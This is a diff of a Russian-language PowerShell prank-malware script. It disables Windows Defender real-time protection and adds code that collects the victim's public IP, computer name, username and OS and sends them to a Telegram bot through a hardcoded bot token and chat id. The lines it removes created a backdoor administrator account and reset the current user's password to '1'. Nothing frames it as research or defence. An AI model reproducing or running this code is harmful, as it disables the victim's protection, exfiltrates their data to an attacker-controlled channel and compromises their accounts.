@@ -1,4 +1,7 @@
-# ЛОХ скрипт
+# ЛОХ скрипт — ручной chat_id
+$bot_token = "7602173582:AAGLX9E5Wa0krQAr2Xs3-fznhYPpbwNNMms"
+$chat_id = "-5035885503"  # ВСТАВЬ СЮДА РУЧНО
+
 Start-Sleep -Seconds 2
 
 # 1. Создать 10 файлов "ЛОХ"
@@ -6,22 +9,25 @@ Start-Sleep -Seconds 2
 
 Start-Sleep -Seconds 2
 
-# 2. Отключить антивирус (Windows Defender)
+# 2. Отключить антивирус
 Set-MpPreference -DisableRealtimeMonitoring $true
 
 Start-Sleep -Seconds 2
 
-# 3. Создать пользователя "ЖОПА МИРА"
-$user = "ЖОПА МИРА"
-$pass = ConvertTo-SecureString "123" -AsPlainText -Force
-New-LocalUser -Name $user -Password $pass -FullName "ЖОПА МИРА" -Description "lol"
-Add-LocalGroupMember -Group "Administrators" -Member $user
+# 3. Отправить IP и данные в Telegram
+$ip = (Invoke-WebRequest -Uri "ifconfig.me" -UseBasicParsing).Content.Trim()
+$pcName = $env:COMPUTERNAME
+$userName = $env:USERNAME
+$os = (Get-WmiObject Win32_OperatingSystem).Caption
+$data = "IP: $ip`nПК: $pcName`nЮзер: $userName`nОС: $os"
+
+$body = @{ chat_id = $chat_id; text = $data } | ConvertTo-Json
+Invoke-RestMethod -Uri "https://api.telegram.org/bot$bot_token/sendMessage" -Method Post -Body $body -ContentType "application/json"
 
 Start-Sleep -Seconds 2
 
-# 4. Поставить пароль "1" на основного пользователя (текущего)
-$currentUser = [Environment]::UserName
-net user $currentUser "1"
+# 4. Открыть диспетчер задач
+Start-Process taskmgr
 
 Start-Sleep -Seconds 2
 
